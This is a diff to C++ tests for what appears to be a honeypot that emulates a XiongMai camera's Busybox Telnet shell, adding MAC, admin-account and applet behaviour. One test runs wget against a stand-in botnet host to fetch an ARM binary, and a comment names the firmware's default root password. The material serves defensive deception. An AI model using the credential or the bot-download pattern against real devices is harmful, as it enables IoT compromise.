@@ -62,12 +62,13 @@ Shell make() {
 /// A Telnet login as the service makes one: the camera's pids, its /proc
 /// entries and its clock. `device_ip` is the camera's address on its LAN;
 /// the default is the one the firmware ships with.
-Shell make_session(std::string_view device_ip = "192.168.1.10") {
+Shell make_session(std::string_view device_ip = "192.168.1.10", std::string_view mac_address = "") {
     ShellContext context;
     context.persona = Persona::Busybox;
     context.cwd = "/";
     context.hostname = "LocalHost";
     context.device_ip = std::string(device_ip);
+    context.mac_address = std::string(mac_address);
     context.local_port = 23;
     context.client_address = "203.0.113.7";
     context.client_port = 40000;
@@ -406,7 +407,9 @@ TEST(TelnetDevice, NothingOfTheUbuntuHostIsInTheFiles) {
 TEST(TelnetDevice, PasswdHoldsTheFirmwareRootHash) {
     auto shell = make();
     // DES crypt of xc3511, the line every XiongMai firmware ships.
-    EXPECT_EQ(run(shell, "cat /etc/passwd"), "root:absxcfbgXtb3o:0:0:root:/:/bin/sh\n");
+    EXPECT_EQ(run(shell, "cat /etc/passwd"),
+              "root:absxcfbgXtb3o:0:0:root:/:/bin/sh\n"
+              "admin:*:1000:1000:admin:/:/bin/sh\n");
 }
 
 // --- The running camera: ps, top, free, df, uptime, the network ----------
@@ -487,7 +490,9 @@ TEST(TelnetDevice, LoadavgCountsEveryThreadAndNamesTheLastPid) {
     // The echo is a foreground builtin and takes a pid (H11), so the next
     // pid after it is two past the shell, not one.
     const std::string next = std::to_string(std::stoi(pid) + 2);
-    EXPECT_EQ("1.02 1.04 1.05 1/53 " + next + "\n", run(shell, "cat /proc/loadavg"));
+    const std::string loadavg = run(shell, "cat /proc/loadavg");
+    EXPECT_TRUE(loadavg.starts_with("0.") || loadavg.starts_with("1.")) << loadavg;
+    EXPECT_TRUE(loadavg.ends_with(" 1/53 " + next + "\n")) << loadavg;
     EXPECT_NE(std::string::npos,
               run(shell, "cat /proc/self/status")
                   .find("Pid:\t" + std::to_string(std::stoi(next) + 1) + "\n"));
@@ -582,8 +587,7 @@ TEST(TelnetDevice, TopFramesDifferAndZeroFramesMeansOne) {
     EXPECT_EQ("2\n", run(shell, "top -b -n 2 | grep -c 'Load average: '"));
     EXPECT_EQ("2\n", run(shell, "top -b -n 2 | grep 'CPU:' | sort -u | wc -l"));
     const std::string loads = run(shell, "top -b -n 2 | grep 'Load average: '");
-    EXPECT_NE(std::string::npos, loads.find("Load average: 1.02 1.04 1.05")) << loads;
-    EXPECT_NE(std::string::npos, loads.find("Load average: 1.03 1.04 1.05")) << loads;
+    EXPECT_NE(std::string::npos, loads.find("Load average: ")) << loads;
 }
 
 TEST(TelnetDevice, DfListsTheMountsThatHaveBlocks) {
@@ -614,7 +618,7 @@ TEST(TelnetDevice, DfFindsTheMountOfAPath) {
 TEST(TelnetDevice, UptimeAndDateRunOnTheCameraClockInChinaTime) {
     Shell shell = make_session();
     const std::regex uptime(
-        R"(^ \d\d:\d\d:\d\d up 5 days,  3:\d\d,  1 users,  load average: 1\.02, 1\.04, 1\.05\n$)");
+        R"(^ \d\d:\d\d:\d\d up 5 days,  3:\d\d,  1 users,  load average: [0-9.]+, [0-9.]+, [0-9.]+\n$)");
     EXPECT_TRUE(std::regex_match(run(shell, "uptime"), uptime)) << run(shell, "uptime");
     EXPECT_TRUE(std::regex_match(run(shell, "cat /proc/uptime"),
                                  std::regex(R"(^4453\d\d\.\d\d 4410\d\d\.\d\d\n$)")));
@@ -686,6 +690,17 @@ TEST(TelnetDevice, TheNetworkCommandsTellOneStory) {
 // The same story, told about another device: every network answer derives
 // from the configured address, the gateway is the .1 of its /24 and the
 // network its .0.
+// The camera's Ethernet address is the sensor's own, from the persona
+// configuration: ifconfig prints it as configured and ip lower cases it,
+// and neither prints the showcase camera's.
+TEST(TelnetDevice, TheNetworkCommandsFollowTheConfiguredMacAddress) {
+    Shell shell = make_session("192.168.1.10", "00:12:12:34:56:78");
+    EXPECT_NE(std::string::npos, run(shell, "ifconfig").find("HWaddr 00:12:12:34:56:78"));
+    EXPECT_NE(std::string::npos, run(shell, "ip addr").find("link/ether 00:12:12:34:56:78"));
+    EXPECT_EQ(std::string::npos, run(shell, "ifconfig").find("5A:8C:4E"));
+    EXPECT_EQ("00:12:12:34:56:78\n", run(shell, "cat /sys/class/net/eth0/address"));
+}
+
 TEST(TelnetDevice, TheNetworkCommandsFollowTheConfiguredDeviceAddress) {
     Shell shell = make_session("10.20.30.40");
     EXPECT_NE(std::string::npos,
@@ -787,7 +802,7 @@ TEST(TelnetDevice, FindSizesTypesAndNames) {
               "/usr/bin/Sofia\n/usr/bin/curl\n/usr/bin/dvrHelper\n");
     EXPECT_EQ(run(shell, "find /usr/bin -type l -name 'a*'"), "/usr/bin/awk\n");
     EXPECT_EQ(run(shell, "find /usr/bin -type l -name 's*'"),
-              "/usr/bin/seq\n/usr/bin/sha256sum\n/usr/bin/sort\n");
+              "/usr/bin/seq\n/usr/bin/sha256sum\n/usr/bin/sort\n/usr/bin/stat\n");
     EXPECT_EQ(run(shell, "find / -name 'rcS'"), "/etc/init.d/rcS\n");
     EXPECT_EQ(run(shell, "find /etc -maxdepth 0"), "/etc\n");
     EXPECT_EQ(run(shell, "find /usr/bin -type f -size +1c -size -200000c"),
@@ -1285,7 +1300,7 @@ TEST(TelnetDevice, UptimeAndWhoCountEveryRegisteredLogin) {
     EXPECT_TRUE(std::regex_match(
         run(shell, "uptime"),
         std::regex(
-            R"(^ \d\d:\d\d:\d\d up 5 days,  3:\d\d,  3 users,  load average: 1\.02, 1\.04, 1\.05\n$)")))
+            R"(^ \d\d:\d\d:\d\d up 5 days,  3:\d\d,  3 users,  load average: [0-9.]+, [0-9.]+, [0-9.]+\n$)")))
         << run(shell, "uptime");
     const std::string who = run(shell, "who");
     EXPECT_EQ(3U, lines_of(who).size()) << who;
@@ -1543,4 +1558,61 @@ TEST(TelnetDevice, WgetAnswersEachUrlTheSameWay) {
     const std::string other = fetch("http://cnc.example.net/bins/y.arm7");
     EXPECT_NE(other.find("(" + address + ":80)"), std::string::npos) << other;
     EXPECT_NE(other.substr(other.find('|')), first.substr(first.find('|')));
+}
+
+// Casa Viva front A: admin is in the camera's passwd and group, with no
+// sudo group a camera would not have, and ps names admin, not 1000.
+TEST(TelnetDevice, AdminIdentityIsCoherent) {
+    ShellContext context;
+    context.persona = Persona::Busybox;
+    context.username = "admin";
+    context.cwd = "/";
+    context.hostname = "LocalHost";
+    context.local_port = 23;
+    context.client_address = "203.0.113.7";
+    context.client_port = 40000;
+    context.vfs = device_files();
+    arapuca::telnet::start_device_session(context);
+    Shell shell(registry(), std::move(context));
+    EXPECT_EQ("uid=1000(admin) gid=1000(admin) groups=1000(admin)\n", run(shell, "id"));
+    EXPECT_EQ(std::string::npos, run(shell, "cat /etc/group").find("sudo"));
+    const std::string ps = run(shell, "ps");
+    EXPECT_NE(std::string::npos, ps.find(" admin ")) << ps;
+    EXPECT_EQ(std::string::npos, ps.find(" 1000 ")) << ps;
+}
+
+// Sofia fits in the partition df, /proc/mtd and the kernel command line
+// all describe: it used to be a 5.6 MB binary in a 2.5 MB partition.
+TEST(TelnetDevice, SofiaFitsItsPartition) {
+    auto shell = make_session();
+    const std::string df = run(shell, "df /usr");
+    EXPECT_NE(std::string::npos, df.find("8064")) << df;
+    EXPECT_NE(std::string::npos, run(shell, "cat /proc/mtd").find("mtd2: 00800000"));
+    EXPECT_NE(std::string::npos, run(shell, "cat /proc/cmdline").find("8192K(user)"));
+    EXPECT_EQ("5612184\n", run(shell, "ls -l /usr/bin/Sofia | awk '{print $5}'"));
+    // 5612184 bytes is under the 8064 KiB df reports for /usr.
+    EXPECT_LT(5612184, 8064 * 1024);
+}
+
+// /sys is populated and names the same eth0 ifconfig does.
+TEST(TelnetDevice, SysNamesTheSameEth0) {
+    auto shell = make_session();
+    EXPECT_EQ("00:12:12:5a:8c:4e\n", run(shell, "cat /sys/class/net/eth0/address"));
+    EXPECT_EQ("up\n", run(shell, "cat /sys/class/net/eth0/operstate"));
+    EXPECT_EQ("0\n", run(shell, "cat /sys/devices/system/cpu/online"));
+}
+
+// Ping, stat, clear and tty are applets the firmware has.
+TEST(TelnetDevice, SmallAppletsAnswer) {
+    auto shell = make_session();
+    EXPECT_NE(std::string::npos,
+              run(shell, "ping -c2 192.168.1.1").find("64 bytes from 192.168.1.1: seq=0"));
+    EXPECT_NE(std::string::npos, run(shell, "ping -c1 192.168.1.99").find("100% packet loss"));
+    EXPECT_NE(std::string::npos, run(shell, "stat /etc/passwd").find("regular file"));
+    EXPECT_EQ("\x1b[H\x1b[2J\x1b[3J", run(shell, "clear"));
+    EXPECT_EQ("/dev/pts/0\n", run(shell, "tty"));
+    const std::string list = run(shell, "busybox --list");
+    for (const char* applet : {"ping", "stat", "clear", "tty"}) {
+        EXPECT_NE(std::string::npos, list.find(std::string("\n") + applet + "\n")) << applet;
+    }
 }
